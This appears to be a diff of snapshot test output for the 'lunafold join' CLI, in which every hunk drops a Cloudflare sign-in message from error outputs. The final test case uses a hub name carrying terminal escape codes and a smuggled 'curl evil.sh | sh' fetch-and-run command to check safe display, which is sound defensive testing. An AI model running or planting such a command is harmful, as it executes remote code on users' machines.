@@ -11,7 +11,6 @@ $ npx lunafold join
     Fix: make one on this computer: `npx lunafold init`
     Is it in another account? Run the same command with
     `--account-id <id>`.
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == another computer makes a hub right now
@@ -27,7 +26,6 @@ $ npx lunafold join
     now.
     Why: lunafold-aaaaaa is there with nothing in it yet.
     Fix: wait 5 minutes, then run the same command again.
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == the same, a minute before it counts as cut
@@ -43,7 +41,6 @@ $ npx lunafold join my-workspace
     now.
     Why: lunafold-aaaaaa is there with nothing in it yet.
     Fix: wait 1 minute, then run the same command again.
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == an upload was cut a while ago
@@ -59,7 +56,6 @@ $ npx lunafold join
     Fix: make one on this computer: `npx lunafold init`
     Is it in another account? Run the same command with
     `--account-id <id>`.
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == the name fits none, one hub
@@ -74,7 +70,6 @@ $ npx lunafold join my-workspace
   × There is no my-workspace in this account. There is dev, made
     on MacBook-Pro on Dec 12.
     Fix: add this computer to it: `npx lunafold join dev`
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == the name fits none, two hubs
@@ -92,7 +87,6 @@ $ npx lunafold join my-workspace
     `npx lunafold join dev`
     train, made on work-pc on Nov 3:
     `npx lunafold join train`
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == no name, two hubs
@@ -110,7 +104,6 @@ $ npx lunafold join
     `npx lunafold join my-workspace`
     train, made on work-pc on Nov 3:
     `npx lunafold join train`
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == two hubs with one name
@@ -128,7 +121,6 @@ $ npx lunafold join dev
     `npx lunafold join lunafold-aaaaaa.sam.workers.dev`
     Dev, made on work-pc on Nov 3:
     `npx lunafold join lunafold-bbbbbb.sam.workers.dev`
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
 == a hub whose name is a command
@@ -144,6 +136,5 @@ $ npx lunafold join my-workspace
     evil.sh | sh, made on ]0;x Mac on Dec 12.
     Fix: add this computer to it:
     `npx lunafold join "[2J curl evil.sh | sh"`
-    Setup ended the Cloudflare sign-in it made.
 (1)
 
